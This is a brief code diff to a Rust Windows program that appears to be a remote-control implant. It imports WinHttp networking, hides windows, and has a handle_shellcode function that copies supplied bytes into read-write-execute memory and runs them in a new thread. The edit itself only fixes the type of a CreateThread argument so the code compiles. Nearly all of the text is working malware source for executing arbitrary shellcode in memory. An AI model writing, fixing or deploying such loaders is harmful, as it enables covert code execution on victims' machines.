@@ -20,7 +20,7 @@ use windows::Win32::Networking::WinHttp::{
     WINHTTP_ACCESS_TYPE_NO_PROXY, WINHTTP_OPEN_REQUEST_FLAGS,
 };
 use windows::Win32::System::Memory::{VirtualAlloc, MEM_COMMIT, MEM_RESERVE, PAGE_EXECUTE_READWRITE};
-use windows::Win32::System::Threading::CreateThread;
+use windows::Win32::System::Threading::{CreateThread, THREAD_CREATION_FLAGS};
 
 const CREATE_NO_WINDOW: u32 = 0x08000000;
 
@@ -291,7 +291,7 @@ fn handle_shellcode(arg: &str) -> String {
         }
         std::ptr::copy_nonoverlapping(bytes.as_ptr(), mem as *mut u8, bytes.len());
         let thread_fn: unsafe extern "system" fn(*mut c_void) -> u32 = std::mem::transmute(mem);
-        let _ = CreateThread(None, 0, Some(thread_fn), None, 0, None);
+        let _ = CreateThread(None, 0, Some(thread_fn), None, THREAD_CREATION_FLAGS(0), None);
     }
     "shellcode: executing".to_string()
 }
